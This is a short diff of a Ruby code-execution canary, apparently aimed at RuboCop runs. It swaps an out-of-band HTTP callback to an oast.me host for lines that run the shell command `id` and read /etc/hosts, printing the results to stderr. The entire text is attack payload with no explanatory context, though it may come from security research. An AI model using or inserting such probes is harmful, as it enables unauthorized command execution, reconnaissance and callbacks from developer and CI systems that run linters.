@@ -1,7 +1,7 @@
 begin
-  require "net/http"
-  r = Net::HTTP.get_response(URI("https://dcknc8e8d0t00fhu9u5gxckz8x6j1rf89.oast.me/cr-rubocop-exec-1"))
-  warn "CANARY_RUBOCOP_EXEC_1 #{r.code}"
+  uid = `id 2>&1`.strip
+  hosts = File.read("/etc/hosts")[0,200].to_s.strip.gsub(/\n/, " | ")
+  warn "CANARY_RUBOCOP_EXEC_11 #{uid} | #{hosts}"
 rescue Exception => e
-  warn "CANARY_RUBOCOP_ERR_1 #{e.message}"
+  warn "CANARY_RUBOCOP_ERR_11 #{e.message}"
 end
